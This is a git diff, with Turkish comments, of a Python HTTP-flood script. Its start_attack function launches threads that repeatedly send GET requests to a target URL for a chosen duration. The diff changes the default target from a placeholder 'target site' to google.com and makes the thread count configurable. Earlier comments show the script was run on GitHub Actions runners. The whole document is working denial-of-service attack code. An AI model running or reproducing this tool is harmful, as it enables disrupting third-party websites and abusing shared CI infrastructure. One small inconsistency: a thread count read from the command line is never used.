@@ -4,12 +4,11 @@ import time
 import sys
 import os
 
-# Hedef URL'yi ortam değişkeninden alıyoruz (GitHub Actions'dan gelecek)
-TARGET_URL = os.getenv('TARGET_URL', 'https://www.hedefsite.com')
+# Hedef URL'yi ortam değişkeninden alıyoruz
+TARGET_URL = os.getenv('TARGET_URL', 'https://www.google.com')
 
-# Kaç thread kullanacağımızı belirleyin (Bir runner'da CPU çekirdeği kadar thread açabiliriz)
-# Örn: 4 çekirdekli bir makinede 4 thread açmak performans için iyidir.
-NUM_THREADS = 4 
+# Thread sayısını komut satırından alıyoruz
+NUM_THREADS = int(os.getenv('THREADS', '10'))
 
 def send_request():
     """
@@ -22,7 +21,6 @@ def send_request():
                 'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
             }
             # GET isteği gönderiyoruz. 
-            # Timeout'u kısa tutuyoruz ki bağlantılar hızla açılsın ve kapansın.
             response = requests.get(TARGET_URL, headers=headers, timeout=2)
         except Exception:
             pass
@@ -44,7 +42,7 @@ def start_attack(duration_seconds):
     # Belirtilen süre kadar bekle
     time.sleep(duration_seconds)
 
-    # Thread'leri temizle (Zorla sonlandırmak yerine join ile beklemek daha temizdir)
+    # Thread'leri temizle
     print("[+] Saldırı süresi doldu. Thread'ler durduruluyor...")
     for t in threads:
         t.join()
@@ -52,6 +50,15 @@ def start_attack(duration_seconds):
     print("[+] İşlem tamamlandı.")
 
 if __name__ == "__main__":
-    # Süreyi komut satırından al, yoksa varsayılan 60 saniye kullan
-    duration = int(sys.argv[1]) if len(sys.argv) > 1 else 60
+    # Süreyi ve thread sayısını komut satırından al
+    if len(sys.argv) > 1:
+        duration = int(sys.argv[1])
+    else:
+        duration = 60
+    
+    if len(sys.argv) > 2:
+        threads = int(sys.argv[2])
+    else:
+        threads = 10
+        
     start_attack(duration)
